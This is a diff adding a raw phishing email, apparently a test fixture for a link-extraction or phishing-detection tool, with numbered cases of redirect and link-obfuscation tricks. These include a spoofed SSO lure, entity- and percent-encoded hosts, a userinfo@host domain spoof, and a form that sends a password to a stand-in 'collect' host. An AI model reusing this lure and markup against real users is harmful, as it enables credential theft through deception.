@@ -1,0 +1,27 @@
+Return-Path: <alert@phish-mailer.example>
+Received: from mta.phish-mailer.example ([93.184.216.199])
+	by mx01.recipient-org.example with ESMTP id A1010;
+	Thu, 18 Dec 2026 02:45:00 +0000
+From: "SSO Portal" <sso@phish-mailer.example>
+To: user@recipient-org.example
+Subject: Action Required: Re-authenticate Corporate Session
+Date: Thu, 18 Dec 2026 02:45:00 +0000
+Message-ID: <20261218024500.10@phish-mailer.example>
+MIME-Version: 1.0
+Content-Type: text/html; charset="UTF-8"
+
+<html><head>
+<meta http-equiv="refresh" content="5; url=https://meta-redirect.phish-stage.example/landing">
+<script>window.location='https://js-blocked.phish-stage.example/x';</script>
+</head><body>
+<p>1. Entity-encoded deceptive link:</p>
+<a href="&#104;&#116;&#116;&#112;&#115;&#x3a;&#x2f;&#x2f;entity-login.phish-stage.example/sso?u=1&amp;v=2"
+   ping="https://ping1.phish-stage.example/hit https://ping2.phish-stage.example/hit"
+   data-saferedirecturl="https://redir-attr.phish-stage.example/go">https://sso.trusted-corp.example/login</a>
+<p>2. Embedded authority credentials spoofing trusted domain:</p>
+<a href='https://sso.trusted-corp.example:443@cred-spoof.phish-stage.example/auth'>Verify SSO Session</a>
+<p>3. Percent-encoded host and unclosed malformed anchor tag:</p>
+<a href=https://%70%65%72%63%65%6E%74-host.phish-stage.example/%6C%6F%67%69%6E>Unclosed link<div>
+<p>4. Defanged indicator in body: hxxps://defanged-c2[.]phish-stage[.]example/beacon</p>
+<form action="https://form-post.phish-stage.example/collect"><input type="password" name="pw"></form>
+</body></html>
